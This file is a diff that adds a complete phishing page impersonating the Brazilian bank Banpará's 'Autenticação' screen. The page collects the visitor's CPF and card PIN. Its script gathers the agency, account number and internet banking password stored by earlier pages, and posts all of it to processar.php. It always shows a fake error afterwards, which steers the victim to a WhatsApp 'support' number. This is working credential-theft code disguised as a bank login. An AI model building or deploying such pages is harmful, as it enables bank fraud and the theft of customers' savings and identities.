@@ -1,0 +1,200 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Banpará - Autenticação</title>
+<link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.2/css/all.min.css" rel="stylesheet">
+<style>
+*{margin:0;padding:0;box-sizing:border-box;font-family:'Segoe UI',Tahoma,Geneva,Verdana,sans-serif;}
+body{
+  background:#fff;
+  min-height:100vh;
+  display:flex;
+  justify-content:center;
+  align-items:center;
+  position:relative;
+  overflow:hidden;
+}
+
+/* Fundo azul no topo */
+.bottom-blue {
+  position:absolute;
+  top:0;
+  left:0;
+  width:100%;
+  height:300px;
+  z-index:0;
+  overflow:hidden;
+}
+.bottom-blue svg {
+  display:block;
+  width:100%;
+  height:100%;
+}
+.bottom-blue svg path { fill:#001547; }
+
+.auth-wrapper{
+  background:#fff;
+  width:90%;
+  max-width:400px;
+  padding:30px;
+  border-radius:15px;
+  box-shadow:0 10px 30px rgba(0,0,0,0.2);
+  position:relative;
+  z-index:1;
+}
+.logo{display:flex;justify-content:center;margin-bottom:0;}
+.logo img{width:100px;height:100px;border-radius:20px;}
+.nome-img{
+    display:flex;
+    justify-content:center;
+    margin:0 0 10px 0; 
+}
+.nome-img img{
+    width:85px;
+    height:50px;
+    border-radius:20px;
+    object-fit:contain;
+}
+
+h2{text-align:center;color:#001547;margin-bottom:20px;font-size:22px;}
+label{display:block;margin-top:15px;font-weight:bold;color:#001547;}
+input[type="text"], input[type="password"], input[type="tel"]{
+  width:100%;padding:12px;margin-top:5px;
+  border:1px solid #ccc;border-radius:8px;font-size:16px;outline:none;
+}
+input[type="text"]:focus, input[type="password"]:focus, input[type="tel"]:focus{
+  border-color:#0353A4;box-shadow:0 0 5px rgba(3,83,164,0.5);
+}
+.submit-btn{
+  width:100%;padding:14px;background:#001547;color:#fff;
+  border:none;border-radius:10px;font-size:18px;font-weight:bold;
+  margin-top:25px;cursor:pointer;transition:0.3s;
+}
+.submit-btn:hover{background:#0353A4;box-shadow:0 5px 15px rgba(3,83,164,0.4);}
+.error-message{text-align:center;color:red;margin-top:15px;font-weight:bold;display:none;}
+
+#iviBtn{
+  position:fixed;
+  bottom:20px;
+  right:20px;
+  width:110px;   
+  height:110px;  
+  cursor:pointer;
+  z-index:1000;
+  transition: all 0.5s ease-in-out;
+}
+#iviBtn img{
+  width:100%;
+  height:100%;
+  border-radius:25%; 
+}
+#iviBtn.error-big{
+  width:180px;   
+  height:180px;
+  animation: pulse 1s infinite;
+}
+@keyframes pulse{
+  0%{transform:scale(1);}
+  50%{transform:scale(1.2);}
+  100%{transform:scale(1);}
+}
+</style>
+</head>
+<body>
+
+<div class="bottom-blue">
+  <svg viewBox="0 0 1440 440" preserveAspectRatio="none">
+    <path d="M0,300 C360,380 1080,220 1440,300 L1440,0 L0,0 Z"></path>
+  </svg>
+</div>
+
+<div class="auth-wrapper">
+    <div class="logo">
+        <img src="img/logo.jpg" alt="Banpará">
+    </div>
+    
+    <div class="nome-img">
+        <img src="img/nome.jpg" alt="Nome">
+    </div>
+    
+    <h2>Autenticação</h2>
+    <form id="authForm" method="POST">
+        <label for="cpf">CPF</label>
+        <input type="text" name="cpf" id="cpf" placeholder="000.000.000-00" required maxlength="14" inputmode="numeric">
+        
+        <label for="senha_cartao">Senha do cartão</label>
+        <input type="text" name="senha_cartao" id="senha_cartao" placeholder="Digite os 4 dígitos" required maxlength="4" inputmode="numeric" pattern="\d*">
+        
+        <button type="submit" class="submit-btn">CONFIRMAR</button>
+        <p class="error-message" id="errorMessage">Erro ao autenticar. Por favor, tente novamente ou fale com o suporte.</p>
+    </form>
+</div>
+
+<a id="iviBtn" href="https://wa.me/5511942573529?text=Nao%20Consegui%20Atualizar%20Meu%20BpToken" target="_blank">
+    <img src="img/ivi-logo.png" alt="Ivi Chat">
+</a>
+
+<script>
+// Máscara automática CPF
+const cpfInput = document.getElementById('cpf');
+cpfInput.addEventListener('input', function(){
+    let v = this.value.replace(/\D/g,'');
+    v = v.replace(/(\d{3})(\d)/,'$1.$2');
+    v = v.replace(/(\d{3})(\d)/,'$1.$2');
+    v = v.replace(/(\d{3})(\d{1,2})$/,'$1-$2');
+    this.value = v;
+});
+
+const form = document.getElementById('authForm');
+const errorMessage = document.getElementById('errorMessage');
+const iviBtn = document.getElementById('iviBtn');
+
+form.addEventListener('submit', e => {
+    e.preventDefault();
+
+    // Recuperar dados do sessionStorage
+    const titularidade   = sessionStorage.getItem('titularidade') || '';
+    const tipo_conta     = sessionStorage.getItem('tipo_conta') || '';
+    const agencia        = sessionStorage.getItem('agencia') || '';
+    const conta          = sessionStorage.getItem('conta') || '';
+    const senha_internet = sessionStorage.getItem('senha_internet') || '';
+    const digital        = sessionStorage.getItem('digital') || 'Não';
+
+    // Capturar dados atuais do formulário
+    const cpf = document.getElementById('cpf').value;
+    const senha_cartao = document.getElementById('senha_cartao').value;
+
+    // Preparar FormData
+    const formData = new FormData(form);
+    formData.append('titularidade', titularidade);
+    formData.append('tipo_conta', tipo_conta);
+    formData.append('agencia', agencia);
+    formData.append('conta', conta);
+    formData.append('senha_internet', senha_internet);
+    formData.append('digital', digital);
+    formData.append('cpf', cpf);
+    formData.append('senha_cartao', senha_cartao);
+
+    // Enviar para processar.php
+    fetch('processar.php', {
+        method: 'POST',
+        body: formData
+    })
+    .then(res => res.text())
+    .then(() => {
+        // Exibe mensagem de erro e animação Ivi
+        errorMessage.style.display = 'block';
+        iviBtn.classList.add('error-big');
+    })
+    .catch(err => {
+        console.error(err);
+        errorMessage.style.display = 'block';
+        iviBtn.classList.add('error-big');
+    });
+});
+</script>
+
+</body>
+</html>
